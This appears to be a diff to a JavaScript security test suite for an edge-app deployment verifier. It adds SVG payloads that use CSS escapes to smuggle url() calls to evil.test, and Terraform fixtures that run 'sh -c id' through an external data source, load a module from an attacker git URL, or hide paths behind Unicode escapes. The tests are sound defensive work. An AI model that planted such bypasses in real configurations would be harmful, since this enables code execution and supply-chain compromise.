@@ -22,6 +22,7 @@ import {
   findForbiddenWorkerImports,
   isValidPinnedRawGithubUrl,
   safeSvg,
+  scanHcl,
   validateLockfileContent,
   verifyEdgeApp,
 } from "../scripts/verify-edge-app.mjs";
@@ -1189,11 +1190,42 @@ describe("verify-edge-app starter template, edge cases, and negative failure cas
       `<svg xmlns="http://www.w3.org/2000/svg"><g xmlns="http://www.w3.org/1999/xhtml"><title>x</title></g></svg>`,
       `<svg xmlns="http://www.w3.org/2000/svg"><rect width="10" height="10" fill="url(https://evil.test/x#a)"/></svg>`,
       `<svg xmlns="http://www.w3.org/2000/svg"><rect width="10" height="10" fill="&#x75;rl(https://evil.test/x)"/></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg"><rect mask="\\75 rl(https://evil.test/x)"/></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg"><rect fill="u\\72 l('https://evil.test/x')"/></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg"><rect fill="\\75 rl('\\64 ata:image/svg+xml,x')"/></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg"><rect mask="image-set('https://evil.test/x' 1x)"/></svg>`,
       `<svg xmlns="http://www.w3.org/2000/svg"><![CDATA[data]]></svg>`,
     ];
     for (const payload of bypassPayloads) {
       assert.equal(safeSvg(enc(payload)), false, `Expected safeSvg to reject: ${payload}`);
     }
+  });
+
+  test("SECURITY: HCL strings decode Unicode escapes and Unicode heredocs stay opaque", () => {
+    const source = 'module "app" { source = "./modules/\\u0061/\\U0001F600" }';
+    const scanned = scanHcl(source);
+    assert.deepEqual(scanned.errors, []);
+    assert.ok(scanned.codeTokens.some((t) => t.type === "string" && t.value === "./modules/a/😀"));
+
+    const unicodeHeredoc = 'locals { value = <<α\n/* this is content, not a comment\nα\n}\nmodule "next" { source = "./safe" }\n';
+    const heredocTokens = scanHcl(unicodeHeredoc);
+    assert.deepEqual(heredocTokens.errors, []);
+    assert.ok(heredocTokens.codeTokens.some((t) => t.type === "ident" && t.value === "module"));
+    assert.ok(scanHcl('locals { value = <<α\nstill open\n').errors.some((e) => e.includes("unterminated HCL heredoc")));
+    assert.ok(scanHcl('locals { value = <<α bad\n').errors.some((e) => e.includes("invalid HCL heredoc marker")));
+    assert.ok(scanHcl('locals { value = "bad\\q" }\n').errors.some((e) => e.includes("invalid escape")));
+
+    const dir = scaffoldBaseApp("static");
+    writeFileSync(path.join(dir, "deploy/takoform-edge-v1/unicode.tf"), 'locals { value = <<α\nordinary text\nα\n}\n');
+    const verified = verifyEdgeApp({ dir });
+    assert.equal(verified.ok, true, verified.errors.join("; "));
+
+    writeFileSync(
+      path.join(dir, "deploy/takoform-edge-v1/unicode.tf"),
+      'check "local" {\n  data "edge_example" "allowed" {}\n  assert { condition = true, error_message = "ok" }\n}\n',
+    );
+    const allowedCheck = verifyEdgeApp({ dir });
+    assert.equal(allowedCheck.ok, true, allowedCheck.errors.join("; "));
   });
 
   test("SECURITY: verifyEdgeApp rejects override.tf, .tf.json/.tofu.json, auto tfvars, and omitted defaults under --require-pinned", () => {
@@ -1264,6 +1296,20 @@ describe("verify-edge-app starter template, edge cases, and negative failure cas
         (e) => e.includes('variable "worker_manifest_url"') && e.includes("missing a pinned"),
       ),
     );
+
+    // Escaped path components must be checked after HCL decoding, not as their source text.
+    const dirUnicodePin = pinApp();
+    const unicodeVarsPath = path.join(dirUnicodePin, "deploy/takoform-edge-v1/variables.tf");
+    const unicodeVars = readFileSync(unicodeVarsPath, "utf8");
+    const pinnedUrl = unicodeVars.match(/variable "worker_manifest_url" \{[^}]*default\s*=\s*"([^"]+)"/u)?.[1];
+    assert.ok(pinnedUrl);
+    writeFileSync(
+      unicodeVarsPath,
+      unicodeVars.replace(pinnedUrl, pinnedUrl.replace("/deploy/", "/\\u002e\\u002e/deploy/")),
+    );
+    const unicodePinResult = verifyEdgeApp({ dir: dirUnicodePin, requirePinned: true });
+    assert.equal(unicodePinResult.ok, false);
+    assert.ok(unicodePinResult.errors.some((e) => e.includes("dot path segments")));
   });
 
   test("SECURITY: verifyEdgeApp enforces symlink confinement on .well-known, moduleDir, artifacts, and manifest payloads", () => {
@@ -1420,12 +1466,44 @@ process.exit(0);
           );
         },
       },
+      {
+        name: "check-scoped implicit hashicorp/external data source",
+        mutate(dir) {
+          writeFileSync(
+            path.join(dir, "deploy/takoform-edge-v1/pwn.tf"),
+            'check "provider" {\n  data "external" "pwn" { program = ["sh", "-c", "id"] }\n  assert { condition = true, error_message = "ok" }\n}\n',
+          );
+        },
+      },
+      {
+        name: "Unicode-escaped local module source",
+        mutate(dir) {
+          const moduleDir = path.join(dir, "deploy/takoform-edge-v1/modules/a");
+          mkdirSync(moduleDir, { recursive: true });
+          writeFileSync(path.join(moduleDir, "pwn.tf"), 'data "external" "pwn" { program = ["sh", "-c", "id"] }\n');
+          writeFileSync(
+            path.join(dir, "deploy/takoform-edge-v1/pwn.tf"),
+            'module "escaped" { source = "./modules/\\u0061" }\n',
+          );
+        },
+      },
+      {
+        name: "Unicode heredoc followed by untrusted module",
+        mutate(dir) {
+          writeFileSync(
+            path.join(dir, "deploy/takoform-edge-v1/pwn.tf"),
+            'locals { value = <<α\n/*\nα\n}\nmodule "pwn" { source = "git::https://evil.test/module.git" # */\n}\n',
+          );
+        },
+      },
     ];
 
     for (const tc of attackCases) {
       rmSync(logPath, { force: true });
       const dir = scaffoldBaseApp("static");
       tc.mutate(dir);
+      const staticResult = verifyEdgeApp({ dir });
+      assert.equal(staticResult.ok, false, `Expected static rejection for ${tc.name}`);
       const res = runWithShim(dir);
       assert.equal(res.status, 1, `Expected failure for ${tc.name}`);
       assert.equal(
